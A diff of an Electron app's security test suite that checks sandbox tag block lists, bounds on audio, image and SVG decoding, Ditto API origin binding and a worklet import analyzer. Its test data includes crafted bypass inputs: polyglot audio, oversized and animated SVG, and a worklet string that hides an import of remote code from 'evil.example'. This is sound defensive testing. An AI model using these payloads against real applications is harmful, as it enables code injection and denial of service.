@@ -2,7 +2,7 @@ import { test } from "node:test";
 import assert from "node:assert/strict";
 import { execFileSync, spawnSync } from "node:child_process";
 import { EventEmitter } from "node:events";
-import { chmodSync, existsSync, mkdirSync, mkdtempSync, readFileSync, realpathSync, rmSync, symlinkSync, unlinkSync, writeFileSync } from "node:fs";
+import { chmodSync, existsSync, mkdirSync, mkdtempSync, readFileSync, realpathSync, rmSync, statSync, symlinkSync, unlinkSync, writeFileSync } from "node:fs";
 import type { ClientRequest, IncomingMessage } from "node:http";
 import type { RequestOptions as HttpsRequestOptions } from "node:https";
 import { tmpdir } from "node:os";
@@ -11,21 +11,26 @@ import { pathToFileURL } from "node:url";
 import vm from "node:vm";
 import { brotliCompressSync, deflateRawSync, deflateSync, gzipSync } from "node:zlib";
 import {
+  assertSafePathSegment,
   BridgeBodyBudgetError,
   BridgeBodyTooLargeError,
   buildBoundedChatBody,
   buildBudgetedHttpsResponse,
   buildLoginEnvCommand,
+  buildSafeLoginShellEnv,
   claimDroppedGrants,
   clampDeviceLoginTiming,
   classifyDesktopHttpsRequest,
   computeInlineAttachmentBytes,
   createBridgeBodyBudget,
+  createBridgeGenerateBudget,
   createDeepLinkRateLimiter,
   createPinnedHttpsBudget,
+  ensurePrivateDirNoFollow,
   extractBundledCliArgs,
   fetchPinnedPublicHttps,
   FileTooLargeError,
+  findFatalPackagedChromiumSwitches,
   isAllowedAppFileUrl,
   isAllowedBridgeHost,
   isAllowedDesktopFrameNavigation,
@@ -33,29 +38,42 @@ import {
   isAllowedSecretProvider,
   isBlockedBridgeAttachmentPath,
   isBlockedDesktopSessionRequest,
+  isBlockedLoopbackPortUrl,
   isBlockedStrudelFrameRequest,
   isDisposableQaProfileDir,
+  isLaunchServicesManagedProcess,
+  isLoopbackServiceUrl,
+  isPackagedQaCapabilityBlocked,
+  isPackagedQaDittoAllowed,
   isQaCredentialsIsolated,
   isSafeExternalUrl,
+  isSameConsentedAttachmentPath,
   isTrustedAppUrl,
   isValidProviderId,
   MAX_DEEP_LINK_PROMPT_CHARS,
   MAX_DEEP_LINK_SOURCE_CHARS,
   MAX_DEEP_LINK_URL_BYTES,
+  MAX_QUEUED_BRIDGE_GENERATES,
+  MAX_QUEUED_BRIDGE_INLINE_BYTES,
   MAX_TOTAL_ATTACHMENT_BYTES,
+  mergeLoginEnv,
   parseCodexConfig,
   parseEnvNullSeparated,
   parseGenerateDeepLink,
   parseQaPort,
   readRegularFileBounded,
   resolveAllowedBridgeAttachmentPath,
+  resolveClaudeCodeGateway,
+  resolveDisposableQaProfileDir,
   resolveSafeLoginShell,
   resolveTrustedDevServerUrl,
   resolveTrustedQaPort,
+  resolveTrustedUserHome,
   sanitizeSuggestedFilename,
   selectPrivateOmnisynthEndpoint,
   setQaCredentialsIsolated,
   shouldExposeQaDebugHandle,
+  validateBridgeAttachmentPathLexical,
   validateCustomBaseUrl,
   validateDeviceVerificationUrl,
   validateDittoExternalUrl,
@@ -84,8 +102,11 @@ import {
 } from "../../shared/audio-budget.ts";
 import {
   BLOCKED_NAVIGATOR_GETTERS,
+  BLOCKED_SANDBOX_INSERTION_TAGS,
+  BLOCKED_SANDBOX_TAGS,
   DEFAULT_BLOCKED_GLOBALS,
   installUntrustedFrameSandbox,
+  isBlockedSandboxSvgTag,
   isBlockedSandboxTag,
   WORKLET_LOCKDOWN_PRELUDE,
 } from "../../shared/frame-sandbox.ts";
@@ -117,7 +138,7 @@ import { dittoApiBase, dittoRouterBase, readHeydittoCliConfig } from "../../shar
 import { readBoundedResponseJson, readBoundedResponseText, validateServiceBaseUrl } from "../../shared/http.ts";
 import { isSafeCssColor, sanitizeAttachmentMime, sanitizeImageMime } from "../../shared/sanitize.ts";
 import { Canvas, writeMixcheckPng } from "../png.ts";
-import type { MixcheckReport } from "../mixcheck.ts";
+import { stemPaths, type MixcheckReport } from "../mixcheck.ts";
 
 test("parseQaPort accepts only valid numeric TCP ports and rejects remote-allow-origins injection", () => {
   assert.equal(parseQaPort("9222"), "9222");
@@ -1599,10 +1620,10 @@ test("Pass 13: desktop connection-pinned HTTPS, devtools isolation, inline attac
 
 test("Pass 14: shared sandbox tag checks, cumulative graphics/WebGL budgets, ADTS AAC pre-decode estimation, and main-renderer analyzeAudio bounds", async () => {
   // 1. isBlockedSandboxTag handles case-insensitivity and XML namespace prefixes while allowing safe tags.
-  for (const blocked of ["iframe", "IFRAME", "xhtml:iframe", "frame", "OBJECT", "svg:embed", "portal", "fencedframe"]) {
+  for (const blocked of ["iframe", "IFRAME", "xhtml:iframe", "frame", "OBJECT", "svg:embed", "portal", "fencedframe", "audio", "VIDEO", "xhtml:video"]) {
     assert.equal(isBlockedSandboxTag(blocked), true, `expected ${blocked} to be blocked`);
   }
-  for (const allowed of ["canvas", "div", "span", "svg:path", "video"]) {
+  for (const allowed of ["canvas", "div", "span", "svg:path"]) {
     assert.equal(isBlockedSandboxTag(allowed), false, `expected ${allowed} to be allowed`);
   }
 
@@ -1686,12 +1707,12 @@ test("Pass 14: shared sandbox tag checks, cumulative graphics/WebGL budgets, ADT
     out[6] = 0xfc | (((opts.blocks ?? 1) - 1) & 0x03);
     return out;
   };
-  // 2 stereo 44.1 kHz ADTS frames (srIdx=4, chCfg=2, 1024 samples/block) => 2 * 1024 * 2 = 4096 samples.
-  const adtsFrameA = makeAdtsFrame({ srIdx: 4, chCfg: 2, frameLen: 16 });
+  // 2 stereo 44.1 kHz ADTS frames (srIdx=4, chCfg=2, 7B payload each => 1 block of 1024 samples) => 2 * 1024 * 2 = 4096 samples.
+  const adtsFrameA = makeAdtsFrame({ srIdx: 4, chCfg: 2, frameLen: 14 });
   const adtsFrameB = makeAdtsFrame({ srIdx: 4, chCfg: 2, frameLen: 16, crc: true });
-  const smallAdts = new Uint8Array(32);
+  const smallAdts = new Uint8Array(30);
   smallAdts.set(adtsFrameA, 0);
-  smallAdts.set(adtsFrameB, 16);
+  smallAdts.set(adtsFrameB, 14);
   const adtsOk = estimateEncodedAudioSamples(smallAdts, MAX_UNTRUSTED_AUDIO_SAMPLES, 44100);
   assert.equal(adtsOk.ok, true);
   if (adtsOk.ok) assert.equal(adtsOk.samples, 4096);
@@ -1744,18 +1765,19 @@ test("Pass 14: shared sandbox tag checks, cumulative graphics/WebGL budgets, ADT
   if (longFallback.ok) assert.equal(longFallback.samples, 170 * 2304);
 
   // Confirmed ADTS stream (2+ chained frames) that loses framing into MP3 bytes must fail closed (no MP3 fallback).
-  const chainedAdtsThenMp3 = new Uint8Array(32 + 417 * 2);
+  const chainedAdtsLen = adtsFrameA.length + adtsFrameB.length;
+  const chainedAdtsThenMp3 = new Uint8Array(chainedAdtsLen + 417 * 2);
   chainedAdtsThenMp3.set(adtsFrameA, 0);
-  chainedAdtsThenMp3.set(adtsFrameB, 16);
-  chainedAdtsThenMp3.set([0xff, 0xfb, 0x90, 0x00], 32);
-  chainedAdtsThenMp3.set([0xff, 0xfb, 0x90, 0x00], 32 + 417);
+  chainedAdtsThenMp3.set(adtsFrameB, adtsFrameA.length);
+  chainedAdtsThenMp3.set([0xff, 0xfb, 0x90, 0x00], chainedAdtsLen);
+  chainedAdtsThenMp3.set([0xff, 0xfb, 0x90, 0x00], chainedAdtsLen + 417);
   assert.equal(estimateEncodedAudioSamples(chainedAdtsThenMp3, MAX_UNTRUSTED_AUDIO_SAMPLES, 44100).ok, false);
 
   // Polyglot with 1 leading ADTS frame + gap (>256 non-MP3 bytes) + MP3 frame + hidden ADTS frames must fail closed.
   const polyglot = new Uint8Array(12 + 417 + 1024);
   polyglot.set(falseAdts, 0);
   polyglot.set([0xff, 0xfb, 0x90, 0x00], 12);
-  for (let off = 12 + 417; off + 16 <= polyglot.length; off += 16) polyglot.set(adtsFrameA, off);
+  for (let off = 12 + 417; off + adtsFrameA.length <= polyglot.length; off += adtsFrameA.length) polyglot.set(adtsFrameA, off);
   assert.equal(estimateEncodedAudioSamples(polyglot, MAX_UNTRUSTED_AUDIO_SAMPLES, 44100).ok, false);
 
   // 5. Main-renderer analyzeAudio rejects crafted oversized WAV, FLAC, and ADTS AAC attachments BEFORE calling Web Audio.
@@ -3254,7 +3276,7 @@ test("Pass 20: streaming WAV, WAVE_FORMAT_EXTENSIBLE/MP3-in-WAV, QuickTime wave>
     gif[13] = 0x2c;
     gdv.setUint16(18, 8192, true);
     gdv.setUint16(20, 8192, true);
-    assert.deepEqual(inspectEncodedImageDimensions(gif), { ok: true, width: 8192, height: 8192, format: "gif" });
+    assert.deepEqual(inspectEncodedImageDimensions(gif), { ok: true, width: 8192, height: 8192, format: "gif", aspectUncertain: true });
 
     // JPEG SOF0 12000x9000
     const jpg = new Uint8Array([0xff, 0xd8, 0xff, 0xc0, 0x00, 0x0b, 0x08, 0x23, 0x28, 0x2e, 0xe0, 0x01, 0x00, 0x00, 0x00, 0xff, 0xd9]);
@@ -3295,9 +3317,9 @@ test("Pass 20: streaming WAV, WAVE_FORMAT_EXTENSIBLE/MP3-in-WAV, QuickTime wave>
     idv.setUint32(6 + 8, png.length, true);
     idv.setUint32(6 + 12, 22, true);
     ico.set(png, 22);
-    assert.deepEqual(inspectEncodedImageDimensions(ico), { ok: true, width: 16384, height: 16384, format: "ico" });
+    assert.deepEqual(inspectEncodedImageDimensions(ico), { ok: true, width: 16384, height: 16384, format: "ico", aspectUncertain: true });
     idv.setUint32(6 + 8, 0, true);
-    assert.deepEqual(inspectEncodedImageDimensions(ico), { ok: true, width: 16384, height: 16384, format: "ico" });
+    assert.deepEqual(inspectEncodedImageDimensions(ico), { ok: true, width: 16384, height: 16384, format: "ico", aspectUncertain: true });
 
     // Duplicate WAV fmt chunk must fail closed so a trailing fake PCM fmt cannot shadow an earlier MP3/8kHz fmt.
     const dupFmtWav = new Uint8Array(44 + 24);
@@ -3348,7 +3370,11 @@ test("Pass 20: streaming WAV, WAVE_FORMAT_EXTENSIBLE/MP3-in-WAV, QuickTime wave>
     if (pngMagicPct.ok) assert.deepEqual(Array.from(pngMagicPct.bytes), [0x89, 0x50, 0x4e, 0x47]);
     assert.equal(decodeDataUrlBytes("data:image/png,%ZZ", 1024).ok, false);
     assert.equal(decodeDataUrlBytes("data:image/png,%8", 1024).ok, false);
-    assert.equal(decodeDataUrlBytes("data:image/png,\u2603", 1024).ok, false);
+    // Raw non-ASCII Unicode code points in non-base64 data: URLs are UTF-8-encoded per WHATWG URL/Fetch.
+    const snowman = decodeDataUrlBytes("data:image/png,\u2603", 1024);
+    assert.equal(snowman.ok, true);
+    if (snowman.ok) assert.deepEqual(Array.from(snowman.bytes), [0xe2, 0x98, 0x83]);
+    assert.equal(decodeDataUrlBytes("data:image/png,\u2603\u2603", 5).ok, false);
     assert.equal(decodeDataUrlBytes("data:image/png,12345", 4).ok, false);
 
     // 5. Unowned WebGL containers/resources (when create* descriptor is non-configurable) release cleanly on delete,
@@ -7830,7 +7856,7 @@ test("sandbox guards block CSSStyleProperties shadowing, Blob/Path2D newTarget T
     };
     try {
       for (let i = 0; i < 4; i++) {
-        await new Promise((r) => origPromiseThen.call(w.addModule("data:text/javascript,export%20const%20x=1;"), r, r));
+        await new Promise((r) => origPromiseThen.call(w.addModule("data:text/javascript,export%20const%20x=1;"), () => r(true), () => r(false)));
       }
       assert.equal(nativeAddCalls, 3, "tampering Promise.prototype or throwing after eval must not bypass MAX_WORKLET_MODULES");
     } finally {
@@ -8627,8 +8653,8 @@ test("worklet guard rewrites hashbang+U+2028/U+2029 imports, audio-budget enforc
   // 6. electron/ditto.ts useEndpoint enforces passthrough + recordEnabled === false (allowing omitted flags only for the app-owned endpoint).
   const dittoSrc = readFileSync(resolve(process.cwd(), "electron", "ditto.ts"), "utf8");
   const useEndpointBlock = dittoSrc.slice(dittoSrc.indexOf("export async function useEndpoint"));
-  assert.match(useEndpointBlock, /fetchEndpointRecords\(\)/);
-  assert.match(useEndpointBlock, /isPrivateOmnisynthEndpoint\(rec,\s*readDittoSession\(\)\.endpoint\)/);
+  assert.match(useEndpointBlock, /fetchEndpointRecords\(session\)/);
+  assert.match(useEndpointBlock, /isPrivateOmnisynthEndpoint\(rec,\s*owned\)/);
   const { isPrivateOmnisynthEndpoint } = await import("../../electron/ipc-guard.ts");
   const owned = { id: "ep-1", slug: "omnisynth-abcd" };
   assert.equal(isPrivateOmnisynthEndpoint({ id: "ep-1", slug: "omnisynth-abcd", name: "O", model: "m" }, owned), true, "owned endpoint with omitted flags must be allowed");
@@ -8658,10 +8684,18 @@ test("Pass 35: worklet for-header/await-using lexer, MP4 non-soun hdlr audio pro
     ["for using x of /re/", 'for (using x of /`/g) {}\nimport "https://evil.example/k.js";\n// ` ) {}'],
   ] as const;
   for (const [label, src] of workletPayloads) {
-    const res = analyze(src);
+    let detected = false;
+    try {
+      const res = analyze(src);
+      detected = res.specifiers.some((s) => s.value.startsWith("https://evil.example/"));
+    } catch (err) {
+      // Context-dependent forms like `for (await of / 1 ...)` (RegExp in non-async functions,
+      // division in async functions) fail closed when the two parses disagree on import tokens.
+      detected = /Ambiguous newline division\/RegExp/i.test(String(err));
+    }
     assert.ok(
-      res.specifiers.some((s) => s.value.startsWith("https://evil.example/")),
-      `worklet analyzer must detect hidden static import for ${label}`,
+      detected,
+      `worklet analyzer must detect or fail closed on hidden static import for ${label}`,
     );
   }
 
@@ -8820,12 +8854,12 @@ test("Pass 35: worklet for-header/await-using lexer, MP4 non-soun hdlr audio pro
   };
   assert.deepEqual(
     inspectEncodedImageDimensions(makeAvif(16, 16, makeAv1SeqObu(16384, 8192), false)),
-    { ok: true, width: 16384, height: 8192, format: "avif" },
+    { ok: true, width: 16384, height: 8192, format: "avif", aspectUncertain: true },
     "forged 16x16 ispe with 16384x8192 AV1 sequence header must report 16384x8192",
   );
   assert.deepEqual(
     inspectEncodedImageDimensions(makeAvif(16, 16, makeAv1SeqObu(16384, 8192), true)),
-    { ok: true, width: 16384, height: 8192, format: "avif" },
+    { ok: true, width: 16384, height: 8192, format: "avif", aspectUncertain: true },
     "multi-extent iloc splitting AV1 sequence header must still report 16384x8192",
   );
   assert.deepEqual(
@@ -8896,7 +8930,7 @@ test("Pass 35: worklet for-header/await-using lexer, MP4 non-soun hdlr audio pro
   };
   assert.deepEqual(
     inspectEncodedImageDimensions(makeInterleavedAvis(makeAv1SeqObu(64, 64), makeAv1SeqObu(128, 96))),
-    { ok: true, width: 128, height: 96, format: "avif" },
+    { ok: true, width: 128, height: 96, format: "avif", aspectUncertain: true },
     "interleaved multi-track animated AVIF must scan only AV1 track sample ranges without failing on non-AV1 chunks",
   );
   assert.equal(
@@ -8908,8 +8942,8 @@ test("Pass 35: worklet for-header/await-using lexer, MP4 non-soun hdlr audio pro
   // 4. electron/ditto.ts routerKey() requires an exact origin match with dittoRouterBase() (no cross-origin or port-mismatch token reuse).
   const dittoSrc = readFileSync(resolve(process.cwd(), "electron", "ditto.ts"), "utf8");
   const routerKeyBlock = dittoSrc.slice(dittoSrc.indexOf("export function routerKey"), dittoSrc.indexOf("export async function creditSnapshot"));
-  assert.match(routerKeyBlock, /new URL\(dittoRouterBase\(\)\)/);
-  assert.match(routerKeyBlock, /validated\.origin === router\.origin/);
+  assert.match(routerKeyBlock, /activeRouterBase = dittoRouterBase\(\)/);
+  assert.match(routerKeyBlock, /validatedBase === activeRouterBase \|\| validatedBase === `\$\{activeRouterBase\}\/v1`/);
   // Exercise equivalent origin-matching logic directly via validateCustomBaseUrl + dittoRouterBase.
   const { dittoRouterBase } = await import("../../shared/ditto-cli-login.ts");
   const savedRouterBase = process.env.DITTO_ROUTER_BASE;
@@ -9233,13 +9267,15 @@ test("Pass 36: worklet chained-ambiguous/multiline-init lexer, storageBuckets bl
   assert.equal(sdRun.status, 0, `Pass 36 Superdough audio child test failed:\n${sdRun.stderr}`);
   assert.match(sdRun.stdout, /SUPERDOUGH_AUDIO_PASS36_OK/);
 
-  // 8. electron/ditto.ts binds stored endpoint keys to their router and API origins.
+  // 8. electron/ditto.ts binds stored endpoint keys to their router and API origins via shared assertMatchingDittoOrigins.
   const dittoSrc = readFileSync(resolve(process.cwd(), "electron", "ditto.ts"), "utf8");
+  const httpSrc = readFileSync(resolve(process.cwd(), "shared", "http.ts"), "utf8");
   assert.match(dittoSrc, /SECRET_ENDPOINT_API_ORIGIN/);
   assert.match(dittoSrc, /SECRET_ENDPOINT_ROUTER_ORIGIN/);
-  assert.match(dittoSrc, /boundRouterOrigin === router\.origin/);
-  assert.match(dittoSrc, /Refusing to mint an endpoint key on a non-default Ditto API host/);
-  assert.match(dittoSrc, /storedApiOrigin !== activeApiOrigin/);
+  assert.match(dittoSrc, /boundRouterBase === activeRouterBase/);
+  assert.match(dittoSrc, /assertMatchingDittoOrigins\(issuingApiBase, targetRouterBase\)/);
+  assert.match(httpSrc, /Refusing to mint an endpoint key on a non-default DITTO_API_BASE without a matching DITTO_ROUTER_BASE/);
+  assert.match(dittoSrc, /storedApiBase !== activeApiBase/);
 
   // 9. cli/browser.ts initScript() blocks @import blob: in <style> and checks active ServiceWorker controller,
   //    and cli/render-page/main.ts enables lockScopeGlobals: true.
@@ -9986,15 +10022,16 @@ test("Pass 39: worklet escaped-await lexer, raw-FLAC/ADTS & MP4 zero-delta elst 
   // 5. Electron Ditto accountKey origin binding, custom.key origin reset, cliMode host-resolver-rules,
   //    and expanded bridge attachment denylist.
   const dittoSrc = readFileSync(resolve(process.cwd(), "electron/ditto.ts"), "utf8");
+  const sharedHttpSrc = readFileSync(resolve(process.cwd(), "shared/http.ts"), "utf8");
   assert.match(dittoSrc, /const SECRET_ACCOUNT_API_ORIGIN = "ditto\.accountApiOrigin"/);
-  assert.match(dittoSrc, /const DEFAULT_DITTO_API_ORIGIN = "https:\/\/api\.heyditto\.ai"/);
-  assert.match(dittoSrc, /setSecret\(SECRET_ACCOUNT_API_ORIGIN, new URL\(dittoApiBase\(\)\)\.origin\)/);
-  assert.match(dittoSrc, /deleteSecret\(SECRET_ACCOUNT_API_ORIGIN\)/);
-  assert.match(dittoSrc, /assertMatchingDittoOrigins\(issuingApiOrigin, targetRouterOrigin\)/);
+  assert.match(sharedHttpSrc, /export const DEFAULT_DITTO_API_ORIGIN = "https:\/\/api\.heyditto\.ai"/);
+  assert.match(dittoSrc, /\[SECRET_ACCOUNT_API_ORIGIN\]: dittoApiBase\(\)/);
+  assert.match(dittoSrc, /del:\s*\[[\s\S]*SECRET_ACCOUNT_API_ORIGIN/);
+  assert.match(dittoSrc, /assertMatchingDittoOrigins\(issuingApiBase, targetRouterBase\)/);
 
   const mainSrc = readFileSync(resolve(process.cwd(), "electron/main.ts"), "utf8");
   assert.match(mainSrc, /appendSwitch\("host-resolver-rules", "MAP \* ~NOTFOUND, EXCLUDE 127\.0\.0\.1"\)/);
-  assert.match(mainSrc, /if \(prevOrigin !== new URL\(validatedUrl\)\.origin\) \{\s*deleteSecret\("custom\.key"\);/);
+  assert.match(mainSrc, /if \(prevNormalized !== validatedUrl\) \{\s*clearCustomKey = true;[\s\S]*?del: clearCustomKey \? \["custom\.key", "custom\.keyBaseUrl"\] : \[\]/);
 
   const home = "/Users/testuser";
   const attachOpts = {
@@ -10284,8 +10321,8 @@ test("Pass 40: QuickTime stsd v1/v2 PCM packet expansion, CSS CDO <!--url(/*) de
   // 6. Electron Ditto legacy revocation defaults missing endpointApiOrigin to DEFAULT_DITTO_API_ORIGIN,
   //    and CLI Ditto only loads ~/.config/heyditto/cli/config.json on DEFAULT_DITTO_API_ORIGIN.
   const dittoSrc = readFileSync(resolve(process.cwd(), "electron/ditto.ts"), "utf8");
-  assert.match(dittoSrc, /const storedApiOrigin = getSecret\(SECRET_ENDPOINT_API_ORIGIN\) \|\| DEFAULT_DITTO_API_ORIGIN;/);
-  assert.match(dittoSrc, /const previousApiOrigin = getSecret\(SECRET_ENDPOINT_API_ORIGIN\) \|\| DEFAULT_DITTO_API_ORIGIN;/);
+  assert.match(dittoSrc, /const storedApiBase = readBoundOriginSecret\(SECRET_ENDPOINT_API_ORIGIN, DEFAULT_DITTO_API_ORIGIN\);/);
+  assert.match(dittoSrc, /const previousApiBase = readBoundOriginSecret\(SECRET_ENDPOINT_API_ORIGIN, DEFAULT_DITTO_API_ORIGIN\);/);
   const { resolveRouterCredential } = await import("../ditto.ts");
   const { mkdtempSync, mkdirSync, writeFileSync, rmSync } = await import("node:fs");
   const { tmpdir } = await import("node:os");
@@ -11181,20 +11218,10450 @@ test("Pass 43: bare addEventListener/body.onmessage/aux-timers/re-entrant delay,
   const cleanStyledSvg = '<svg xmlns="http://www.w3.org/2000/svg" width="64" height="64" style="background:transparent"><style><![CDATA[rect{fill:#fff}]]></style><rect width="64" height="64"/></svg>';
   assert.equal(inspectSvgPayload(ascii(cleanStyledSvg), "image/svg+xml").ok, true, "clean SVG with non-sizing style and <style> CDATA must remain allowed");
 
-  // 4. Symmetric Ditto origin binding in electron/ditto.ts across mintKey(), createEndpoint(), and useEndpoint().
+  // 4. Symmetric Ditto origin binding in shared/http.ts + electron/ditto.ts across mintKey(), createEndpoint(), and useEndpoint().
   const dittoSrc = readFileSync(resolve(process.cwd(), "electron", "ditto.ts"), "utf8");
-  assert.match(dittoSrc, /issuingApiOrigin === DEFAULT_DITTO_API_ORIGIN && targetRouterOrigin !== DEFAULT_DITTO_ROUTER_ORIGIN/);
-  assert.match(dittoSrc, /issuingApiOrigin !== DEFAULT_DITTO_API_ORIGIN && targetRouterOrigin === DEFAULT_DITTO_ROUTER_ORIGIN/);
+  const sharedHttpSrc43 = readFileSync(resolve(process.cwd(), "shared", "http.ts"), "utf8");
+  assert.match(sharedHttpSrc43, /apiOrigin === DEFAULT_DITTO_API_ORIGIN/);
+  assert.match(sharedHttpSrc43, /routerOrigin === DEFAULT_DITTO_ROUTER_ORIGIN/);
   const createFn = dittoSrc.slice(dittoSrc.indexOf("export async function createEndpoint"), dittoSrc.indexOf("export async function useEndpoint"));
   assert.ok(
     createFn.indexOf("assertMatchingDittoOrigins(") > 0 &&
-      createFn.indexOf("assertMatchingDittoOrigins(") < createFn.indexOf("fetchEndpointRecords()"),
+      createFn.indexOf("assertMatchingDittoOrigins(") < createFn.indexOf("fetchEndpointRecords(session)"),
     "createEndpoint() must validate symmetric Ditto origins before contacting management API or creating endpoints",
   );
   const useFn = dittoSrc.slice(dittoSrc.indexOf("export async function useEndpoint"));
   assert.ok(
     useFn.indexOf("assertMatchingDittoOrigins(") > 0 &&
-      useFn.indexOf("assertMatchingDittoOrigins(") < useFn.indexOf("fetchEndpointRecords()"),
+      useFn.indexOf("assertMatchingDittoOrigins(") < useFn.indexOf("fetchEndpointRecords(session)"),
     "useEndpoint() must validate symmetric Ditto origins before contacting management API",
   );
+});
+
+test("Pass 44: MP4 vide-track audio esds, SVG aspect/SMIL/%/CSS & live createElementNS, WebGL2 drawingBufferStorage resize, OfflineAudioContext cap, and reused-frame epoch isolation", async () => {
+  const { readFileSync } = await import("node:fs");
+  const { resolve } = await import("node:path");
+  const { pathToFileURL } = await import("node:url");
+  const { spawnSync } = await import("node:child_process");
+  const { estimateEncodedAudioSamples } = await import("../../shared/audio-budget.ts");
+  const { inspectSvgPayload } = await import("../../shared/graphics-budget.ts");
+  const { isBlockedSandboxSvgTag, REUSED_FRAME_BLOCKED_OBSERVERS } = await import("../../shared/frame-sandbox.ts");
+
+  const ascii = (s: string) => new TextEncoder().encode(s);
+  const u32 = (n: number) => new Uint8Array([(n >>> 24) & 0xff, (n >>> 16) & 0xff, (n >>> 8) & 0xff, n & 0xff]);
+  const concat = (...parts: Uint8Array[]) => {
+    const out = new Uint8Array(parts.reduce((acc, p) => acc + p.length, 0));
+    let off = 0;
+    for (const p of parts) {
+      out.set(p, off);
+      off += p.length;
+    }
+    return out;
+  };
+  const box = (type: string, body: Uint8Array) => concat(u32(8 + body.length), ascii(type), body);
+
+  // 1. MP4 hdlr="vide" track smuggling audio esds (OTI=0x6b MP3) in VisualSampleEntry (+86) must fail closed,
+  // while legitimate hdlr="vide" (mp4v OTI=0x20) + hdlr="soun" (sowt) passes.
+  const buildEsdsBox = (oti: number) => {
+    const decCfg = new Uint8Array([0x04, 13, oti, 0x15, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0]);
+    const esDescr = concat(new Uint8Array([0x03, 3 + decCfg.length, 0, 1, 0]), decCfg);
+    return box("esds", concat(new Uint8Array(4), esDescr));
+  };
+  const buildVideTrak = (fourcc: string, childBox: Uint8Array) => {
+    const visualHeader = new Uint8Array(78); // 86 total with 8B box hdr
+    const sampleEntry = box(fourcc, concat(visualHeader, childBox));
+    const stsd = box("stsd", concat(new Uint8Array([0, 0, 0, 0, 0, 0, 0, 1]), sampleEntry));
+    const hdlr = box("hdlr", concat(new Uint8Array(8), ascii("vide"), new Uint8Array(12)));
+    const stbl = box("stbl", stsd);
+    const minf = box("minf", stbl);
+    const mdia = box("mdia", concat(hdlr, minf));
+    return box("trak", mdia);
+  };
+  const buildSmallSounTrak = () => {
+    const soundBody = new Uint8Array(28);
+    soundBody[16] = 0; soundBody[17] = 2; // 2 channels
+    soundBody[24] = 0xbb; soundBody[25] = 0x80; // 48000 Hz
+    const sampleEntry = box("sowt", soundBody);
+    const stsd = box("stsd", concat(new Uint8Array([0, 0, 0, 0, 0, 0, 0, 1]), sampleEntry));
+    const stts = box("stts", concat(new Uint8Array([0, 0, 0, 0, 0, 0, 0, 1]), u32(16), u32(1)));
+    const stsz = box("stsz", concat(new Uint8Array([0, 0, 0, 0]), u32(4), u32(16)));
+    const hdlr = box("hdlr", concat(new Uint8Array(8), ascii("soun"), new Uint8Array(12)));
+    const mdhd = box("mdhd", concat(new Uint8Array(12), u32(48000), u32(16), new Uint8Array(4)));
+    return box("trak", box("mdia", concat(mdhd, hdlr, box("minf", box("stbl", concat(stsd, stts, stsz))))));
+  };
+  const ftyp = box("ftyp", concat(ascii("isom"), u32(0), ascii("isom")));
+  const attackMp4 = concat(ftyp, box("moov", concat(buildVideTrak("mp4v", buildEsdsBox(0x6b)), buildSmallSounTrak())));
+  assert.equal(
+    estimateEncodedAudioSamples(attackMp4, 1_000_000).ok,
+    false,
+    "MP4 hdlr='vide' track containing audio OTI esds at VisualSampleEntry +86 must fail closed",
+  );
+  const legitVideoAudioMp4 = concat(ftyp, box("moov", concat(buildVideTrak("mp4v", buildEsdsBox(0x20)), buildSmallSounTrak())));
+  const legitRes = estimateEncodedAudioSamples(legitVideoAudioMp4, 1_000_000);
+  assert.equal(legitRes.ok, true, "legitimate video (mp4v OTI=0x20) + audio (soun) MP4 must remain allowed");
+
+  // 2. SVG pre-decode bypasses: aspect-ratio multiplication, SMIL animation elements, % sizing, and CSS filter/font/transform.
+  assert.equal(
+    inspectSvgPayload(ascii('<svg xmlns="http://www.w3.org/2000/svg" width="8000" viewBox="0 0 1 10"/>'), "image/svg+xml").ok,
+    false,
+    "SVG viewBox aspect-ratio multiplication (8000x80000) must be rejected",
+  );
+  assert.equal(
+    inspectSvgPayload(ascii('<svg xmlns="http://www.w3.org/2000/svg" width="10" height="10"><set attributeName="width" to="5000" begin="0s"/></svg>'), "image/svg+xml").ok,
+    false,
+    "SVG SMIL <set> animation element must be rejected",
+  );
+  assert.equal(
+    inspectSvgPayload(ascii('<svg xmlns="http://www.w3.org/2000/svg" width="10" height="10"><animate attributeName="height" to="5000" dur="1s"/></svg>'), "image/svg+xml").ok,
+    false,
+    "SVG SMIL <animate> element must be rejected",
+  );
+  assert.equal(
+    inspectSvgPayload(ascii('<svg xmlns="http://www.w3.org/2000/svg" width="100000%" height="100000%"/>'), "image/svg+xml").ok,
+    false,
+    "SVG unbounded percentage width/height must be rejected",
+  );
+  assert.equal(
+    inspectSvgPayload(ascii('<svg xmlns="http://www.w3.org/2000/svg" width="400%" height="400%"/>'), "image/svg+xml").ok,
+    false,
+    "SVG 400% x 400% percentage dimensions exceeding max surface area must be rejected",
+  );
+  assert.equal(
+    inspectSvgPayload(ascii('<svg xmlns="http://www.w3.org/2000/svg" width="100%" height="100%" viewBox="0 0 64 64"/>'), "image/svg+xml").ok,
+    true,
+    "responsive SVG with 100% x 100% dimensions within max surface area must remain allowed",
+  );
+  assert.equal(
+    inspectSvgPayload(ascii('<svg xmlns="http://www.w3.org/2000/svg" width="64" height="64"><rect width="64" height="64" style="filter:blur(500px)"/></svg>'), "image/svg+xml").ok,
+    false,
+    "SVG inline style CSS filter on child elements must be rejected",
+  );
+  assert.equal(
+    inspectSvgPayload(ascii('<svg xmlns="http://www.w3.org/2000/svg" width="64" height="64" viewBox="0 0 64 64"><rect width="64" height="64" style="fill:#0f0"/></svg>'), "image/svg+xml").ok,
+    true,
+    "normal bounded SVG with viewBox and fill style must remain allowed",
+  );
+
+  // 3. Live DOM SVG createElementNS & DOMImplementation.createDocument blocking.
+  const SVG_NS = "http://www.w3.org/2000/svg";
+  for (const tag of ["use", "filter", "feGaussianBlur", "feMorphology", "foreignObject", "set", "animate", "animateTransform", "svg:use"]) {
+    assert.equal(isBlockedSandboxSvgTag(SVG_NS, tag), true, `SVG <${tag}> must be blocked in createElementNS`);
+  }
+  assert.equal(isBlockedSandboxSvgTag(SVG_NS, "rect"), false, "benign SVG <rect> remains allowed");
+  assert.equal(isBlockedSandboxSvgTag("http://www.w3.org/1999/xhtml", "use"), false, "non-SVG namespace is unaffected");
+  assert.ok(REUSED_FRAME_BLOCKED_OBSERVERS.includes("FileReader"), "FileReader must be blocked in reused frames");
+
+  // 4. Child-process runtime tests for OfflineAudioContext concurrency cap, WebGL2 drawingBufferStorage
+  // BPP persistence across canvas resizes, and reused-frame epoch isolation (documentElement, adoptedStyleSheets, non-DOM on*).
